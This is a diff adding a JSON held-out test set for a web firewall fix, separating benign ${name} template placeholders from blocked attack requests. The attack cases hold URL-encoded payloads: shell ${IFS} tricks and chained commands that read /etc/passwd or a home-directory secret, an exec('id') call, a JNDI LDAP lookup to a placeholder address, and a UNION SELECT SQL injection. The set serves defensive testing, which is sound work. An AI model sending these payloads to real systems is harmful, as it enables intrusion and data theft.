@@ -1,0 +1,259 @@
+{
+ "schema_version": 1,
+ "description": "Held-out set for issue #305 (texts with ${name} placeholders refused as shell and PHP code). Self-authored and synthetic; reserved example names and documentation addresses only. The benign cases are notification templates, mail merges and translation strings as administrators type them. The attack cases keep the shell, expression and lookup forms, special names that runtimes give a meaning, and placeholders that hide part of a command. Recorded on main before the fix; never tune against these cases, add new ones instead.",
+ "cases": [
+  {
+   "id": "ben-duration",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/admin/notifications/templates/3",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "subject=%5B%7B%7Bproject.name%7D%7D%5D+Build+%23%7B%7Bbuild.id%7D%7D&body=build+%23%7B%7Bbuild.id%7D%7D+finished+after+%24%7Bduration%7D+s",
+   "note": "Build notification with one ${duration} placeholder beside {{mustache}} ones."
+  },
+  {
+   "id": "ben-greeting",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/admin/mail/merge",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=Hi+%24%7Bname%7D%2C+your+order+%24%7Border.id%7D+is+on+its+way.",
+   "note": "Mail merge with a name and a dotted path."
+  },
+  {
+   "id": "ben-user-dotted",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/admin/notifications/templates/1",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=Dear+%24%7Buser.first_name%7D+%24%7Buser.last_name%7D%2C+welcome+back.",
+   "note": "Two dotted placeholders in one sentence."
+  },
+  {
+   "id": "ben-json-values",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/admin/translations/en",
+   "headers": {
+    "Content-Type": "application/json"
+   },
+   "body_json": {
+    "welcome": "Hello ${name}!",
+    "footer": "Sent to ${user.email} at ${sent_at_short}.",
+    "subject": "[${project.name}] Your report"
+   },
+   "note": "Translation strings as JSON values with several placeholders."
+  },
+  {
+   "id": "ben-mixed-styles",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/admin/notifications/templates/7",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=Hi+%7B%7Buser.first_name%7D%7D%2C+build+%24%7Bbuild.id%7D+finished+after+%24%7Bduration%7D+s.+Details%3A+%7B%7Bbuild.url%7D%7D",
+   "note": "Mustache and dollar placeholders side by side (the corpus shape)."
+  },
+  {
+   "id": "ben-many-placeholders",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/admin/notifications/templates/9",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=%24%7Ba%7D+%24%7Bb.c%7D+%24%7Bd%7D+%24%7Be.f%7D+%24%7Bg%7D+%24%7Bh.i%7D",
+   "note": "Six placeholders in one value."
+  },
+  {
+   "id": "ben-text-around",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/admin/mail/merge",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=The+meeting+on+Tuesday+was+moved+to+Thursday+at+3+pm.+Regards%2C+%24%7Bsender.name%7D",
+   "note": "Ordinary prose with one placeholder at the end."
+  },
+  {
+   "id": "ben-dollar-amount",
+   "expect": "allow",
+   "method": "POST",
+   "path": "/admin/mail/merge",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=Your+invoice+of+%24100+is+due%3B+please+pay+by+%24%7Bdue_date%7D.",
+   "note": "A dollar amount beside a placeholder: the $ before 100 matches no rule and opens no placeholder."
+  },
+  {
+   "id": "ben-count-path",
+   "expect": "allow",
+   "method": "GET",
+   "path": "/admin/report?group=${team.name}&limit=25",
+   "note": "A placeholder in a query string beside an ordinary parameter."
+  },
+  {
+   "id": "atk-ifs",
+   "expect": "block",
+   "method": "POST",
+   "path": "/admin/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "t=cat+%24%7BIFS%7D%2Fetc%2Fpasswd",
+   "note": "${IFS} between words of a command (the shell field separator)."
+  },
+  {
+   "id": "atk-ifs-word",
+   "expect": "block",
+   "method": "POST",
+   "path": "/admin/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "t=c%24%7BIFS%7Dat+%2Fetc%2Fpasswd",
+   "note": "A placeholder that hides the space of a command."
+  },
+  {
+   "id": "atk-default-operator",
+   "expect": "block",
+   "method": "POST",
+   "path": "/admin/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "t=%24%7Bx%3A-y%7D",
+   "note": "The shell default-value operator."
+  },
+  {
+   "id": "atk-assignment",
+   "expect": "block",
+   "method": "POST",
+   "path": "/admin/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "t=%24%7Bx%3D%7Bpath%7D%7D",
+   "note": "An assignment inside the braces."
+  },
+  {
+   "id": "atk-nested",
+   "expect": "block",
+   "method": "POST",
+   "path": "/admin/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "t=%24%7B%24%7Bx%7D%7D",
+   "note": "A nested placeholder."
+  },
+  {
+   "id": "atk-bracket",
+   "expect": "block",
+   "method": "POST",
+   "path": "/admin/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "t=%24%7Bpath%5B0%5D%7D",
+   "note": "A bracket inside the braces."
+  },
+  {
+   "id": "atk-call",
+   "expect": "block",
+   "method": "POST",
+   "path": "/admin/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "t=%24%7Bexec%28%27id%27%29%7D",
+   "note": "A call inside the braces."
+  },
+  {
+   "id": "atk-jndi",
+   "expect": "block",
+   "method": "POST",
+   "path": "/admin/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "t=%24%7Bjndi%3Aldap%3A%2F%2F203.0.113.9%3A1389%2Fa%7D",
+   "note": "A lookup expression."
+  },
+  {
+   "id": "atk-class-name",
+   "expect": "block",
+   "method": "POST",
+   "path": "/admin/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "t=%24%7Bclass%7D",
+   "note": "A name that runtimes give a meaning (PHP's class variable)."
+  },
+  {
+   "id": "atk-command-in-text",
+   "expect": "block",
+   "method": "POST",
+   "path": "/admin/notifications/templates/4",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=Hi+%24%7Buser.first_name%7D%2C+please+run+%3B+cat+%2Fetc%2Fpasswd+%24%7Bextra%7D",
+   "note": "A command beside a clean placeholder."
+  },
+  {
+   "id": "atk-sql-in-text",
+   "expect": "block",
+   "method": "POST",
+   "path": "/admin/notifications/templates/5",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "body=Hi+%24%7Buser.first_name%7D%2C+x%27+UNION+SELECT+login+FROM+accounts--+-",
+   "note": "SQL injection beside a clean placeholder."
+  },
+  {
+   "id": "atk-command-in-placeholder",
+   "expect": "block",
+   "method": "POST",
+   "path": "/admin/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "t=%3B+cat+%2Fetc%2Fpasswd+%24%7Buser%7D",
+   "note": "A placeholder appended to a command: nothing else matches the two rules, but the command does (932160)."
+  },
+  {
+   "id": "atk-bare-dollar-word",
+   "expect": "block",
+   "method": "POST",
+   "path": "/admin/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "t=%3B+cat+%24HOME%2Fsecret",
+   "note": "A bare $HOME word after a command: the $ is not part of a placeholder."
+  },
+  {
+   "id": "atk-second-value",
+   "expect": "block",
+   "method": "POST",
+   "path": "/admin/t",
+   "headers": {
+    "Content-Type": "application/x-www-form-urlencoded"
+   },
+   "body": "t=Hi+%24%7Bname%7D&q=%24%7BIFS%7D",
+   "note": "One clean value, one that must not be waived."
+  }
+ ]
+}
